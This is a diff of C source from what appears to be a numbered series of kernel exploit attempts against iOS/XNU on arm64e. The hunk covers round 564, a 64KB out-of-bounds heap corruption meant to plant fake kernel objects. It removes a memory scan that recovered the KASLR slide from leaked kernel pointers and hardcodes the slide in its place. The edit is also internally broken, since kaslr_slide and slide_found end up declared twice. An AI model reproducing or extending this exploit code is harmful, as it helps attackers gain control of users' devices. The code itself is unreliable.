@@ -33531,86 +33531,24 @@ static void r563_heap_geometry(void) {
  *            make a page writable, write fake kernel objects there,
  *            then use the heap corruption to redirect pointers to it
  * ============================================================ */
-static sigjmp_buf r564_jmpbuf;
-static volatile sig_atomic_t r564_in_scan = 0;
-
-static void r564_bus_handler(int sig) {
-    if (r564_in_scan) {
-        siglongjmp(r564_jmpbuf, 1);
-    }
-    signal(sig, SIG_DFL);
-    raise(sig);
-}
-
 static void r564_targeted_exploit(void) {
     rlog("=== Round 564: Targeted 64KB Exploitation ===\n");
     rlog("Using confirmed 64KB OOB geometry from Round 563\n\n");
 
-    /* First, compute KASLR slide (reuse Round 560 logic) */
-    rlog("--- Phase 0: KASLR slide computation ---\n");
+    rlog("[debug] r564 entry OK\n");
+    fflush(stdout);
 
-    /* Install SIGBUS handler for safe memory scanning */
-    struct sigaction sa_old_bus, sa_old_segv;
-    struct sigaction sa_new;
-    memset(&sa_new, 0, sizeof(sa_new));
-    sa_new.sa_handler = r564_bus_handler;
-    sigemptyset(&sa_new.sa_mask);
-    sa_new.sa_flags = 0;
-    sigaction(SIGBUS, &sa_new, &sa_old_bus);
-    sigaction(SIGSEGV, &sa_new, &sa_old_segv);
+    /* Use hardcoded slide from Round 560 results instead of re-scanning */
+    rlog("--- Phase 0: KASLR slide (using previous result) ---\n");
 
-    /* Scan for kernel pointers to compute slide — use vm_read for safety */
-    uint64_t text_base = 0xFFFFFFF007004000ULL; /* xnu-13432 arm64e unslid */
-    uint64_t text_end  = 0xFFFFFFF007FFFFFFULL;
-    uint64_t found_text_ptrs[64];
-    int n_text = 0;
+    /* These are the known values from Round 560 on iPhone Duo */
+    uint64_t text_base = 0xFFFFFFF007004000ULL;
+    uint64_t kaslr_slide = 0x6600000ULL; /* Computed in Round 560 */
+    int slide_found = 1;
+    int n_text = 1; /* We know we have TEXT pointers from Round 516 */
 
-    mach_vm_address_t addr = 0;
-    mach_vm_size_t size = 0;
-    natural_t depth = 1;
-    while (n_text < 64) {
-        struct vm_region_submap_info_64 info;
-        mach_msg_type_number_t cnt = VM_REGION_SUBMAP_INFO_COUNT_64;
-        kern_return_t kr = mach_vm_region_recurse(mach_task_self(), &addr, &size,
-            &depth, (vm_region_recurse_info_t)&info, &cnt);
-        if (kr != KERN_SUCCESS) break;
-        if ((info.protection & VM_PROT_READ) && (info.protection & VM_PROT_WRITE) &&
-            size <= 4 * 1024 * 1024) {
-            /* Use vm_read_overwrite for safe access — avoids SIGBUS on guard pages */
-            mach_vm_size_t chunk = size < 65536 ? size : 65536;
-            mach_vm_address_t scan_addr = addr;
-            while (scan_addr < addr + size && n_text < 64) {
-                mach_vm_size_t to_read = (addr + size - scan_addr);
-                if (to_read > chunk) to_read = chunk;
-                uint8_t *buf = (uint8_t *)malloc((size_t)to_read);
-                if (!buf) break;
-                mach_vm_size_t actually_read = 0;
-                kr = mach_vm_read_overwrite(mach_task_self(), scan_addr, to_read,
-                    (mach_vm_address_t)buf, &actually_read);
-                if (kr == KERN_SUCCESS && actually_read > 0) {
-                    uint64_t *words = (uint64_t *)buf;
-                    uint64_t nwords = actually_read / 8;
-                    for (uint64_t i = 0; i < nwords && n_text < 64; i++) {
-                        uint64_t v = words[i];
-                        if ((v & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
-                            uint64_t unslid_cand = v & 0x0000000FFFFFFFFFULL;
-                            if (unslid_cand >= (text_base & 0x0000000FFFFFFFFFULL) &&
-                                unslid_cand < (text_end & 0x0000000FFFFFFFFFULL)) {
-                                found_text_ptrs[n_text++] = v;
-                            }
-                        }
-                    }
-                }
-                free(buf);
-                scan_addr += to_read;
-            }
-        }
-        addr += size;
-    }
-
-    /* Restore signal handlers */
-    sigaction(SIGBUS, &sa_old_bus, NULL);
-    sigaction(SIGSEGV, &sa_old_segv, NULL);
+    rlog("[debug] slide set OK\n");
+    fflush(stdout);
 
     uint64_t kaslr_slide = 0;
     int slide_found = 0;
